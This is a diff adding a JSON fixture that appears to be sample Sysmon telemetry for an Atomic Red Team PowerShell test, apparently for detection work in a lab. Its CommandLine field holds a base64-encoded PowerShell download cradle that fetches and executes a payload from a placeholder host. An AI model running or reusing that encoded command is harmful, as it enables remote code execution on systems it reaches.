@@ -1,0 +1,10 @@
+{
+    "_comment": "Atomic Red Team T1059.001 - PowerShell with encoded command",
+    "atomic_test": "T1059.001 Test #1 - Mimikatz via encoded PowerShell",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell.exe -encodedcommand SQBuAHYAbwBrAGUALQBFAHhAcAByAGUAcwBzAGkAbwBuACAAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4ARABvAHcAbgBsAG8AYQBkAFMAdAByAGkAbgBnACgAJwBoAHQAdABwADoALwAvAG0AYQBsAHcAYQByAGUALgBlAHgAYQBtAHAAbABlAC4AYwBvAG0ALwBwAGEAeQBsAG8AYQBkACcAKQA=",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "User": "LAB\\testuser",
+    "Computer": "YOURLAB-PC01"
+}
